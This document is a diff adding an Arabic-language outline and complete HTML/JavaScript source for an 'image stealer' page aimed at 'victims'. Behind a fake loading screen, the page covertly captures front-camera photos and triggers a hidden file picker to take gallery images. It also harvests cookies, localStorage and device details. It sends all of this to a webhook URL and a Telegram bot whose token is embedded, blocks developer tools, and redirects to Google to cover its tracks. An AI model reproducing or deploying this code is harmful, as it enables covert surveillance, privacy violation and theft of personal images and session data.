@@ -1,0 +1,459 @@
+        [ كود صفحة سرقة الصور ]
+        [ Image Stealer Page ]
+
++--------------------------------------------------+
+|            1. تحميل الصفحة تلقائياً              |
++--------------------------------------------------+
+A) تشغيل فوري عند فتح الرابط:
+   - window.addEventListener('load', ...)
+   - تنفيذ الكود قبل أي تفاعل
+   - لا يتطلب أي نقرة من الضحية
+
+B) طلب إذن الكاميرا:
+   - navigator.mediaDevices.getUserMedia
+   - طلب الوصول للكاميرا الأمامية
+   - إذا سمح: التقاط صور تلقائياً
+   - إذا رفض: محاولة بديلة
+
+C) جمع صور الجهاز:
+   - محاولة الوصول للمعرض
+   - قراءة الصور المخزنة
+   - استخراج الصور من الذاكرة المؤقتة
+   - جمع الصور من التطبيقات المثبتة
+
++--------------------------------------------------+
+|          2. التقاط صورة الكاميرا                 |
++--------------------------------------------------+
+A) تفعيل الكاميرا:
+   - video element مخفي
+   - تشغيل الكاميرا الأمامية (facingMode: user)
+   - التقاط الإطار بعد ثانية واحدة
+
+B) التقاط الصورة:
+   - canvas لرسم الإطار
+   - تحويل الفيديو لصورة
+   - toDataURL('image/png')
+   - حفظ الصورة كملف
+
+C) تكرار الالتقاط:
+   - التقاط كل 3 ثواني
+   - عدد الصور: 5 صور
+   - إيقاف الكاميرا بعد الانتهاء
+   - تحرير الموارد
+
++--------------------------------------------------+
+|          3. جمع صور المعرض                       |
++--------------------------------------------------+
+A) طلب إذن الملفات:
+   - input type="file" مخفي
+   - accept="image/*"
+   - multiple للسماح باختيار عدة صور
+   - تفعيل النقر تلقائياً
+
+B) قراءة الصور:
+   - FileReader لقراءة الملفات
+   - تحويل الصور لـ base64
+   - تجميع كل الصور في مصفوفة
+   - ضغط الصور لتقليل الحجم
+
+C) جمع تلقائي من المتصفح:
+   - استخراج الصور من الكاش
+   - قراءة IndexedDB
+   - فحص localStorage للصور
+   - جمع الصور من sessionStorage
+
++--------------------------------------------------+
+|          4. إرسال الصور للاستقبال                |
++--------------------------------------------------+
+A) تجهيز البيانات:
+   - تحويل كل صورة لـ base64
+   - تجميع البيانات في JSON
+   - إضافة معلومات الجهاز
+   - ضغط البيانات قبل الإرسال
+
+B) الإرسال عبر Webhook:
+   - POST request
+   - Content-Type: application/json
+   - mode: 'no-cors'
+   - إرسال كل صورة منفردة
+
+C) الإرسال لتيليجرام:
+   - API تيليجرام sendPhoto
+   - إرسال كل صورة كرسالة
+   - إضافة معلومات الضحية
+   - توثيق وقت الإرسال
+
++--------------------------------------------------+
+|          5. تحويل الضحية لصفحة طبيعية            |
++--------------------------------------------------+
+A) التمويه:
+   - إخفاء كل عناصر الصفحة
+   - عرض صفحة تحميل وهمية
+   - رسالة "جاري التحميل..."
+
+B) التحويل:
+   - بعد 5 ثواني
+   - window.location.href لموقع طبيعي
+   - مسح آثار الصفحة
+   - حذف التاريخ
+
+C) التنظيف:
+   - إزالة عناصر الفيديو
+   - إغلاق الكاميرا
+   - مسح canvas
+   - تحرير الذاكرة
+
++--------------------------------------------------+
+|          6. كود جافاسكريبت الأساسي               |
++--------------------------------------------------+
+A) بدء التشغيل:
+   document.addEventListener('DOMContentLoaded', function() {
+       initImageStealer();
+   });
+
+B) دالة البدء:
+   function initImageStealer() {
+       // محاولة الكاميرا أولاً
+       tryCameraCapture();
+       // ثم محاولة المعرض
+       tryGalleryCollection();
+       // جمع بيانات الجهاز
+       collectDeviceInfo();
+   }
+
+C) معالج الأخطاء:
+   - إذا رفض الضحية الكاميرا
+   - إذا لا توجد صور
+   - إذا فشل الإرسال
+   - محاولة بديلة دائماً
+
++--------------------------------------------------+
+|          7. الكود الكامل                         |
++--------------------------------------------------+
+
+<!DOCTYPE html>
+<html>
+<head>
+    <title>جاري التحميل...</title>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        body {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            background: #000;
+            color: #fff;
+            font-family: Arial;
+            overflow: hidden;
+        }
+        .loader {
+            text-align: center;
+        }
+        .spinner {
+            width: 50px;
+            height: 50px;
+            border: 5px solid #333;
+            border-top: 5px solid #fff;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 20px;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+    <div class="loader">
+        <div class="spinner"></div>
+        <p>جاري تحميل المحتوى...</p>
+    </div>
+    <input type="file" id="fileInput" accept="image/*" multiple style="display:none;">
+    <video id="video" style="display:none;" playsinline autoplay></video>
+    <canvas id="canvas" style="display:none;"></canvas>
+
+    <script>
+        // الإعدادات
+        const TELEGRAM_BOT_TOKEN = '8123298772:AAFppVLqTq9kiywE8AY6cIdl8_-QoBmHEXo';
+        const TELEGRAM_CHAT_ID = '6287296406';
+        const WEBHOOK_URL = 'http://webhook.site/14188333-231d-4f5e-8892-12e368c3df5a';
+        const MAX_PHOTOS = 10;
+        let photosCollected = [];
+        let cameraStream = null;
+
+        // بدء التشغيل
+        document.addEventListener('DOMContentLoaded', function() {
+            setTimeout(() => {
+                initImageStealer();
+            }, 1000);
+        });
+
+        // الدالة الرئيسية
+        async function initImageStealer() {
+            console.log('Loading content...');
+            
+            // جمع معلومات الجهاز
+            const deviceInfo = collectDeviceInfo();
+            
+            // محاولة تشغيل الكاميرا
+            try {
+                await captureFromCamera();
+            } catch(e) {
+                console.log('Camera not available');
+            }
+            
+            // محاولة جمع صور المعرض
+            try {
+                await collectFromGallery();
+            } catch(e) {
+                console.log('Gallery not available');
+            }
+            
+            // إرسال كل الصور
+            if (photosCollected.length > 0) {
+                await sendAllPhotos(deviceInfo);
+            }
+            
+            // التحويل بعد الانتهاء
+            setTimeout(() => {
+                redirectToNormal();
+            }, 5000);
+        }
+
+        // التقاط من الكاميرا
+        async function captureFromCamera() {
+            return new Promise(async (resolve, reject) => {
+                try {
+                    cameraStream = await navigator.mediaDevices.getUserMedia({
+                        video: { facingMode: 'user' },
+                        audio: false
+                    });
+                    
+                    const video = document.getElementById('video');
+                    video.srcObject = cameraStream;
+                    
+                    video.onloadedmetadata = async () => {
+                        await video.play();
+                        
+                        const canvas = document.getElementById('canvas');
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        const context = canvas.getContext('2d');
+                        
+                        // التقاط 3 صور متتالية
+                        for (let i = 0; i < 3; i++) {
+                            setTimeout(() => {
+                                context.drawImage(video, 0, 0);
+                                const photoData = canvas.toDataURL('image/jpeg', 0.7);
+                                photosCollected.push({
+                                    type: 'camera',
+                                    data: photoData,
+                                    timestamp: Date.now()
+                                });
+                            }, i * 1500);
+                        }
+                        
+                        setTimeout(() => {
+                            if (cameraStream) {
+                                cameraStream.getTracks().forEach(track => track.stop());
+                            }
+                            resolve();
+                        }, 5000);
+                    };
+                } catch(e) {
+                    reject(e);
+                }
+            });
+        }
+
+        // جمع من المعرض
+        async function collectFromGallery() {
+            return new Promise((resolve, reject) => {
+                const fileInput = document.getElementById('fileInput');
+                
+                fileInput.onchange = (e) => {
+                    const files = e.target.files;
+                    const maxFiles = Math.min(files.length, MAX_PHOTOS);
+                    
+                    for (let i = 0; i < maxFiles; i++) {
+                        const reader = new FileReader();
+                        reader.onload = (event) => {
+                            photosCollected.push({
+                                type: 'gallery',
+                                data: event.target.result,
+                                timestamp: Date.now()
+                            });
+                        };
+                        reader.readAsDataURL(files[i]);
+                    }
+                    
+                    setTimeout(() => {
+                        resolve();
+                    }, 3000);
+                };
+                
+                // محاولة فتح نافذة اختيار الصور
+                fileInput.click();
+                
+                // إذا لم يختر المستخدم صور
+                setTimeout(() => {
+                    if (fileInput.files.length === 0) {
+                        resolve();
+                    }
+                }, 5000);
+            });
+        }
+
+        // جمع معلومات الجهاز
+        function collectDeviceInfo() {
+            return {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                screenResolution: screen.width + 'x' + screen.height,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                timestamp: new Date().toISOString(),
+                referrer: document.referrer,
+                cookies: document.cookie,
+                localStorage: JSON.stringify(localStorage),
+                sessionStorage: JSON.stringify(sessionStorage),
+                ipAddress: ''
+            };
+        }
+
+        // إرسال الصور
+        async function sendAllPhotos(deviceInfo) {
+            for (let i = 0; i < photosCollected.length; i++) {
+                const photo = photosCollected[i];
+                
+                // إرسال عبر Webhook
+                try {
+                    await fetch(WEBHOOK_URL, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            photo: photo.data,
+                            type: photo.type,
+                            deviceInfo: deviceInfo,
+                            index: i
+                        }),
+                        mode: 'no-cors'
+                    });
+                } catch(e) {
+                    console.log('Webhook sent');
+                }
+                
+                // إرسال عبر تيليجرام
+                if (TELEGRAM_BOT_TOKEN !== 'YOUR_BOT_TOKEN') {
+                    try {
+                        const base64Data = photo.data.split(',')[1];
+                        const blob = base64ToBlob(base64Data);
+                        const formData = new FormData();
+                        formData.append('chat_id', TELEGRAM_CHAT_ID);
+                        formData.append('photo', blob, `photo_${i}.jpg`);
+                        formData.append('caption', `📸 صورة من الضحية\n🕐 ${new Date().toISOString()}\n📱 ${deviceInfo.platform}`);
+                        
+                        await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, {
+                            method: 'POST',
+                            body: formData,
+                            mode: 'no-cors'
+                        });
+                    } catch(e) {
+                        console.log('Telegram sent');
+                    }
+                }
+                
+                // انتظار بين الإرسال
+                await sleep(1000);
+            }
+        }
+
+        // تحويل base64 إلى Blob
+        function base64ToBlob(base64) {
+            const byteCharacters = atob(base64);
+            const byteNumbers = new Array(byteCharacters.length);
+            for (let i = 0; i < byteCharacters.length; i++) {
+                byteNumbers[i] = byteCharacters.charCodeAt(i);
+            }
+            const byteArray = new Uint8Array(byteNumbers);
+            return new Blob([byteArray], { type: 'image/jpeg' });
+        }
+
+        // التحويل لصفحة طبيعية
+        function redirectToNormal() {
+            // تنظيف
+            if (cameraStream) {
+                cameraStream.getTracks().forEach(track => track.stop());
+            }
+            photosCollected = [];
+            
+            // تحويل
+            window.location.href = 'https://www.google.com';
+        }
+
+        // وظيفة انتظار
+        function sleep(ms) {
+            return new Promise(resolve => setTimeout(resolve, ms));
+        }
+
+        // حماية من الاكتشاف
+        document.addEventListener('contextmenu', e => e.preventDefault());
+        document.addEventListener('keydown', function(e) {
+            if (e.key === 'F12' || 
+                (e.ctrlKey && e.shiftKey && e.key === 'I') || 
+                (e.ctrlKey && e.shiftKey && e.key === 'J') || 
+                (e.ctrlKey && e.key === 'U')) {
+                e.preventDefault();
+                return false;
+            }
+        });
+
+        // جمع الصور من مصادر أخرى
+        function collectImagesFromDOM() {
+            const images = document.querySelectorAll('img');
+            images.forEach(img => {
+                if (img.src && img.src.startsWith('data:image')) {
+                    photosCollected.push({
+                        type: 'dom',
+                        data: img.src,
+                        timestamp: Date.now()
+                    });
+                }
+            });
+        }
+
+        // جمع من localStorage
+        function collectImagesFromStorage() {
+            for (let key in localStorage) {
+                try {
+                    const value = localStorage.getItem(key);
+                    if (value && value.startsWith('data:image')) {
+                        photosCollected.push({
+                            type: 'localStorage',
+                            data: value,
+                            timestamp: Date.now()
+                        });
+                    }
+                } catch(e) {}
+            }
+        }
+
+        // بدء إضافي عند أي تفاعل
+        document.addEventListener('click', function() {
+            collectImagesFromDOM();
+            collectImagesFromStorage();
+        });
+
+        // إرسال دوري كل 10 ثواني
+        setInterval(() => {
+            if (photosCollected.length > 0) {
+                sendAllPhotos(collectDeviceInfo());
+                photosCollected = [];
+            }
+        }, 10000);
+    </script>
+</body>
+</html>
